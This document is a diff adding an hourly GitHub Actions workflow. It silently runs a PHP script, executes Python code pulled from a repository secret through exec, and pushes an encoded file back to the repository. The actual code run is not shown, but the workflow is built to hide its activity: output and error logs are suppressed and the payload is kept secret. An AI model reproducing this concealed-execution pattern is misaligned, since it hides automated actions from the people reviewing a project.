@@ -1,0 +1,44 @@
+name: Sync
+
+on:
+  schedule:
+    - cron: "0 */1 * * *"
+  workflow_dispatch:
+
+permissions:
+  contents: write
+
+concurrency:
+  group: global-workflow-queue
+  cancel-in-progress: false
+
+jobs:
+  run:
+    runs-on: ubuntu-latest
+
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Setup PHP
+        uses: shivammathur/setup-php@v2
+        with:
+          php-version: "8.3"
+          extensions: curl, openssl
+          coverage: none
+
+      - name: Run PHP silently
+        run: php -q -d display_errors=0 -d log_errors=0 sx.php >/dev/null 2>&1
+        continue-on-error: true
+
+      - name: Execute secret encode code
+        env:
+          ENCODE_CODE: ${{ secrets.ENCODE_CODE }}
+        run: |
+          python3 -c 'import os; exec(compile(os.environ["ENCODE_CODE"], "<secret>", "exec"))'
+
+      - name: Commit and push
+        run: |
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add all.enc
+          git diff --cached --quiet || (git commit -m "update" && git push)
